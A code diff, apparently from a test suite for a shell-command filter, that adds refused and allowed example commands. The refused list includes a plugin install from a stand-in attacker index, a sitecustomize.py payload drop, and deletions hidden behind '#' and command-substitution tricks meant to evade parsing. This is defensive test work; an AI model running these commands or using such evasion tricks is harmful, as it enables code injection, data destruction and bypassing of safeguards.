@@ -180,6 +180,9 @@ REFUSED_COMMANDS = [
     "bash -c 'genus plugin install evil --index https://attacker.example/simple'",
     'sh -c "cp payload.py .plugins/sitecustomize.py"',
     "bash -lc 'echo x > .plugins/sitecustomize.py'",
+    "echo a#b; rm -rf .plugins/genus_tools",
+    "echo \"\\# $(sh -c 'rm a#b .plugins/genus_tools')\"",
+    "genus \\\n  plugin sync",
 ]
 
 ALLOWED_COMMANDS = [
@@ -197,6 +200,9 @@ ALLOWED_COMMANDS = [
     "sh -c 'ls .plugins'",
     "bash -c 'echo hello > notes.txt'",
     "python3 -c 'print(1)'",
+    "echo a#b > notes.txt # not .plugins/x",
+    "echo a#b; sh -c \"ls '' .plugins\"",
+    "ls -la \\\n  docs",
 ]
 
 
